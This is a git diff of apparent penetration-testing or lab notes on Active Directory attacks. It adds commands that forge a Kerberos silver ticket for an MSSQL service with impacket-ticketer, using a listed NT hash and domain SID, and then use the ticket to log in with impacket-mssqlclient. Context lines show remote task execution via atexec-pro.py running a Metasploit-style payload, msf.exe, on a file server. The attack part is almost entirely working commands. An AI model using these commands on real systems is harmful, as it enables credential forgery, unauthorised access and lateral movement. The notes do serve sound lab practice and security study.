@@ -24,3 +24,14 @@ proxychains python3 atexec-pro.py PC-FILESRV01.holo.live -k -no-pass -dc-ip 10.2
 #ATShell (@PC-FILESRV01.holo.live)> C:\Windows\Tasks\msf.exe
 
 ```
+
+another example for MSSQL
+```bash
+# Domain SID + Service hash > get ticket for MSSQL
+impacket-ticketer -nthash 69596c7aa1e8daee17f8e78870e25a5c -domain-sid S-1-5-21-2330692793-3312915120-706255856 -domain breach.vl -spn MSSQLSvc/breachdc.breach.vl:1433 Christine.Bruce
+
+export KRB5CCNAME=Christine.Bruce.ccache 
+
+# get access to MSSQL using ticket
+impacket-mssqlclient Christine.Bruce@BREACHDC.BREACH.VL -k -no-pass
+```
